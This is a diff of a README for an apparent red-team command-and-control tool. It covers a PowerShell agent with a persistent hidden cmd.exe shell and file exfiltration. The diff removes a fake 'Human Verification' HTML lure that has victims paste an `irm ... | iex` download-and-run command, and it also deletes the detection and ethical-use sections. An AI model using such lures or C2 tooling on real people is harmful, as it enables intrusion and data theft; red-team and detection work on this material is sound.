@@ -23,7 +23,6 @@ Super-Simple-C2 consists of two components:
 - **File download** - Pull files from the agent to the server (exfiltrate)
 - **File upload** - Push files from the server to the agent
 
-No additional capabilities are included by design.
 
 ## Architecture
 
@@ -61,14 +60,6 @@ The agent spawns a single `cmd.exe` process at startup with redirected
 stdin/stdout/stderr. Commands are written to stdin, and a unique GUID marker
 is echoed after each command to delimit output completion. Output is read
 asynchronously via `BeginOutputReadLine` / `BeginErrorReadLine`.
-
-This means:
-- Only one `cmd.exe` process is created for the lifetime of the agent
-- Working directory, environment variables, and shell state persist between
-  commands (e.g., `cd C:\temp` followed by `dir` works as expected)
-- No per-command process creation events (significantly quieter on Sysmon
-  Event ID 1 than spawning a new process per command)
-- If the shell exits unexpectedly, it is automatically reinitialized
 
 ## Server Setup
 
@@ -121,12 +112,6 @@ The agent is a PowerShell script that:
 4. Initializes a persistent `cmd.exe` shell with redirected I/O
 5. Registers with the server, then enters a polling loop
 
-### How the server URL injection works
-
-When the server serves `/script.ps1`, it reads the `Host` header from the HTTP
-request and replaces `__SERVER_URL__` in the script with `http://<host>`. This
-means the agent automatically knows which server to call back to, regardless of
-how the victim reached the server (IP, hostname, etc.).
 
 ## ClickFix Demonstration
 
@@ -145,28 +130,6 @@ To demonstrate this in a lab:
    etc.) instructing the user to run the deployment command
 3. When a user executes the command, the agent loads in memory and calls back
 4. Use the operator CLI to interact with the agent
-
-### Example ClickFix HTML page
-
-A minimal example for lab use:
-
-```html
-<!DOCTYPE html>
-<html>
-<head><title>Verification Required</title></head>
-<body>
-  <h2>Human Verification Required</h2>
-  <p>To continue, please verify you are not a robot:</p>
-  <ol>
-    <li>Press <kbd>Windows + R</kbd></li>
-    <li>Type <code>powershell</code> and press Enter</li>
-    <li>Paste the following command and press Enter:</li>
-  </ol>
-  <pre><code>irm http://your-server:8443/script.ps1 | iex</code></pre>
-  <p>Verification will complete automatically.</p>
-</body>
-</html>
-```
 
 ## File Transfer
 
@@ -211,28 +174,6 @@ filename is used as the destination in the agent's working directory:
 The agent fetches the file from the server via HTTP and writes it to the
 specified path on the target.
 
-## Detection Opportunities
-
-This tool is intentionally simple and leaves many artifacts that defenders can
-detect:
-
-**Network:**
-- Plain HTTP (no TLS) to a non-standard port
-- Predictable URL patterns (`/script.ps1`, `/api/tasks/`, `/api/register`)
-- Regular 5-second polling cadence
-- JSON payloads over HTTP
-
-**Endpoint (PowerShell):**
-- `irm | iex` pattern in command line (Script Block Logging Event ID 4104)
-- PowerShell process with network connections to non-standard ports
-- `CSharpCodeProvider` or `CodeDom.Compiler` in .NET assembly loads
-- In-memory assembly compilation
-- `System.Web.Script.Serialization.JavaScriptSerializer` loading
-
-**Endpoint (Process):**
-- Single long-lived `cmd.exe` child of a PowerShell process with redirected I/O
-- PowerShell spawning `cmd.exe` without a visible window
-- Network connections from PowerShell to non-standard ports
 
 ## Limitations
 
@@ -243,13 +184,3 @@ detect:
 - No evasion techniques
 - CodeDom compilation may write temporary files in some .NET versions
 - Persistent shell has a 30-second timeout per command
-
-## Legal / Ethical Use
-
-This tool is provided for authorized security research, red team training, and
-detection engineering only. Only deploy against systems you own or have written
-authorization to test. The authors are not responsible for misuse.
-
-## License
-
-MIT
